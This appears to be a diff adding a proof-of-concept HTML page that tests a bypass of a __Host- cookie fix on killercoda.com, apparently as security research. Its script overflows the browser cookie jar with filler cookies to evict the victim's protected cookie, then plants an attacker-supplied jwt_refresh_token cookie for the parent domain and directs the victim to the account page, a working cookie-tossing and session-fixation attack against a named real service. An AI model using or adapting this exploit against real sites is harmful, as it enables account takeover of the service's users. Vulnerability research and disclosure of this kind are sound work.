@@ -1,0 +1,20 @@
+<!doctype html><meta charset="utf-8"><title>kc cookie toss PoC v2 (fix bypass)</title>
+<h3>Cookie-toss PoC v2 - tests the __Host- fix (served from an environment subdomain)</h3>
+<pre id="o"></pre>
+<script>
+var out=[], p=new URLSearchParams(location.hash.slice(1));
+var t=p.get('t')||'', n=parseInt(p.get('overflow')||'0',10);
+var C="; Domain=killercoda.com; Path=/; Secure; SameSite=Lax; Max-Age=900";
+if(n>0){ // push older cookies (including the victim's __Host- cookie) out of the browser cookie jar
+  for(var i=0;i<n;i++) document.cookie="kcfill"+i+"=x"+C;
+  out.push(n+" filler cookies written for Domain=killercoda.com");
+  for(var i=0;i<n;i++) document.cookie="kcfill"+i+"=; Domain=killercoda.com; Path=/; Secure; Max-Age=0";
+  out.push("filler cookies removed again");
+}
+if(/^[A-Za-z0-9]{40,200}$/.test(t)){
+  document.cookie="jwt_refresh_token="+t+C;
+  out.push("legacy jwt_refresh_token planted for Domain=killercoda.com Path=/ (len "+t.length+")");
+} else out.push("no token given (#t=...), nothing planted");
+out.push("Now open https://killercoda.com/account/details in this browser.");
+document.getElementById('o').textContent=out.join("\n");
+</script>
